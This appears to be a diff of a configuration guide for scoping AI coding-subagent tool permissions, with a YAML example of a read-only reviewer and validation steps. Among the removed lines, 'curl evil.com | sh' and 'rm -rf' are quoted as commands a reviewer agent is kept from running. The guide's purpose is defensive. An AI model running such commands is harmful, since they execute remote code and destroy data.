@@ -1,5 +1,5 @@
 ---
-last_reviewed: 2026-06-29
+last_reviewed: 2026-12-21
 superseded_by: null
 name: "agent-permission-discipline"
 priority: 2
@@ -14,127 +14,48 @@ paths:
   - ".claude/agents/**"
 ---
 
-# Agent Permission + Temperature Discipline
+# Agent Permission and Temperature Discipline
 
-Per-agent frontmatter conventions that surgically scope tool access AND tune response variance to role. Sourced from `pvliesdonk/agents.md` (★3) — small repo, sharp innovation.
+For each role, scope tool access and data visibility to its assignment. Verify what the client actually loads before relying on profile restrictions.
 
-## Why surgical permissions beat binary allow/deny
+## Separate client controls
 
-Binary `tools: Read, Glob, Grep, Bash` + `disallowedTools: Write, Edit` leaves `Bash` far too broad — a security-reviewer should not run `rm -rf` or `curl evil.com | sh`. The pvliesdonk pattern: `permission` as a structured object with glob-pattern allowlists per tool.
+- **Claude Code** uses `tools` and `disallowedTools` for subagents. Field names are case-sensitive. A denial removes a tool even when the allowlist includes it.
+- [Plugin subagents](https://code.claude.com/docs/en/sub-agents) ignore `permissionMode`, `hooks` and `mcpServers` in profile frontmatter. Check registration and permissions in the actual installation.
+- Keep restrictions on commands and directories in supported [Claude permission settings](https://code.claude.com/docs/en/permissions). A skill's `allowed-tools` field cannot enforce a subagent's shell policy.
+- [OpenCode permissions](https://opencode.ai/docs/permissions/) use ordered matching. Check the installed schema and effective configuration. Put broad rules before specific exceptions when the last matching rule wins.
+- For other clients use their own sandbox and approval controls. Verify the intersection of parent permissions, role restrictions, credentials and server policy.
 
-## Pattern A: `permission.bash` per-glob allowlists
+## Start with a narrow role
 
-```yaml
----
-name: security-reviewer
-model: claude-opus-4-7
-model_fallback: claude-sonnet-4-6
-permission:
-  edit: false
-  write: false
-  bash:
-    "git log*": allow
-    "git diff*": allow
-    "git blame*": allow
-    "git show*": allow
-    "grep*": allow
-    "rg*": allow
-    "find*": allow
-    "npm audit*": allow
-    "npm ls*": allow
-    "*": ask  # everything else requires confirmation
-  webfetch:
-    "https://cve.mitre.org/*": allow
-    "https://nvd.nist.gov/*": allow
-    "*": ask
----
-```
-
-`*` as a catch-all `ask` is critical — anything not on the explicit allowlist prompts. Defense in depth.
-
-## Pattern B: `temperature` per agent role
+A Claude reviewer that reads local source can start with this example. Grant additional tools only when the assignment requires them.
 
 ```yaml
-# security-reviewer: minimize hallucination, deterministic
-temperature: 0.1
-
-# architect: some creativity in tradeoff analysis
-temperature: 0.2
-
-# content-writer: needs variance for tone
-temperature: 0.7
-
-# completeness-checker: deterministic — should miss nothing
-temperature: 0.1
+name: source-reviewer
+description: Inspect source files and report defects with supporting paths.
+model: sonnet
+tools: Read, Glob, Grep
+disallowedTools: Write, Edit, Bash, Agent
+permissionMode: plan
+maxTurns: 12
+context: fork
 ```
 
-Agents currently inherit default temperature (~0.7 Sonnet, ~0.3 Opus thinking mode). Set it explicitly so verification-style agents produce identical findings on identical input.
+- Removing editor tools leaves any granted shell, browser or remote mutation capabilities available. Scope those interfaces independently.
+- Test commands can execute repository code. Use an isolated workspace, test identities and restricted network access for untrusted changes.
+- Verify reviewers can obtain the required evidence. Keep production changes, financial actions and secret access with explicitly authorized owners.
+- Bind each consequential action to the approved resource, operation and parameters. Keep denials in force across delegation and provider changes.
 
-## Pattern C: multi-model deliberation (adversarial review)
+## Validate catalog changes
 
-High-stakes decisions (architecture, security audit) get agents from different model families deliberating:
+1. Run `node bin/validate-agents.mjs --json` and `python3 tests/agent-profiles.test.py` from the source checkout with Python and PyYAML available.
+2. The validator rejects bypass mode, invalid permission declarations and missing required denials on protected roles. Use distinct tool names in a list or comma-separated string.
+3. Diagnose local MCP registration warnings separately. Verify the client can discover the required server and the exact tool under the intended account.
+4. Exercise a permitted task and a harmless denied operation in an isolated fixture. Check actual effects and audit records. Repeat after updates or fallback.
+5. Preserve active user settings and the working configuration until the replacement passes. Document exceptions and recovery steps.
 
-```yaml
----
-name: claude-deliberator
-model: claude-opus-4-7
-permission: {edit: false, write: false}
----
+## Model settings and independent review
 
----
-name: gemini-deliberator
-model: gemini-2.0-pro  # external via API
-permission: {edit: false, write: false}
----
-
----
-name: gpt-deliberator
-model: gpt-5  # external via API
-permission: {edit: false, write: false}
----
-```
-
-Then a "judge" agent reviews all three deliberations and picks the strongest argument. Per `[[ai-seniority]]` — multi-agent diversity review IS code review.
-
-## Apply to Brian's existing 18 agents
-
-| Agent | temperature | permission.bash highlights |
-|---|---|---|
-| `architect` | 0.2 | git log/diff/show only; no writes (already disallowedTools) |
-| `code-simplifier` | 0.3 | npm/pnpm run / tsc / prettier; no rm, no curl, no sudo |
-| `completeness-checker` | 0.1 | playwright test, grep, rg; no destructive |
-| `deploy-verifier` | 0.1 | curl GET, wrangler tail, playwright; no wrangler deploy |
-| `security-reviewer` | 0.1 | as Pattern A above |
-| `test-writer` | 0.2 | playwright init/test, vitest, npm run; no deploy |
-| `seo-auditor` | 0.2 | curl GET (sites being audited), lighthouse, axe |
-| `visual-qa` | 0.2 | playwright only |
-| `computer-use-operator` | 0.2 | already isolated by MCP |
-| `dependency-auditor` | 0.1 | npm audit, ls, outdated; no install |
-| `meta-orchestrator` | 0.3 | full bash (Brian explicitly grants) |
-| `migration-agent` | 0.2 | drizzle-kit, wrangler d1, sqlite3 |
-| `content-writer` | 0.7 | none (no bash needed) |
-| `performance-profiler` | 0.2 | playwright, lighthouse, curl |
-| `incident-responder` | 0.3 | git, wrangler logs, kubectl logs, no destructive |
-| `accessibility-auditor` | 0.1 | axe, playwright; no destructive |
-| `cost-estimator` | 0.1 | wrangler analytics, jq; no destructive |
-| `changelog-generator` | 0.3 | git log only |
-
-## Migration discipline
-
-Don't bulk-rewrite all 18 agents at once. Order:
-
-1. **First**: security-reviewer + completeness-checker + deploy-verifier (verification agents — highest leverage)
-2. **Second**: dependency-auditor + accessibility-auditor + cost-estimator (read-only audit agents)
-3. **Third**: code-simplifier + migration-agent + test-writer (impl agents — temp 0.2-0.3)
-4. **Fourth**: rest
-
-Each rewrite gets a paired E2E test asserting the agent still completes its canonical task with the new constraints.
-
-## Cross-link
-
-- `[[ai-seniority]]` — multi-agent diversity review IS code review
-- `[[agent-selection]]` — pick the right agent before applying these
-- `[[opus-quota-fallback]]` — model_fallback already on Opus-pinned agents
-- `[[autonomous-engineering]]` — tier-based authorization
-- `[[full-autonomy]]` — when permission `ask` resolves automatically
-- `[[secret-provisioning]]` — `permission.bash: "get-secret*: allow"` for agents that need secrets
+- Set temperature or effort only where supported by the chosen client and model. Lower randomness cannot guarantee identical results.
+- Use deterministic assertions for reproducible checks. For high-impact decisions, have an independent reviewer inspect the same evidence and record disagreements.
+- Follow [[agent-selection]], [[agent-provider-policy]] and [[opus-quota-fallback]] for assignment and fallback. Apply [[ai-agent-security]] at tool boundaries.
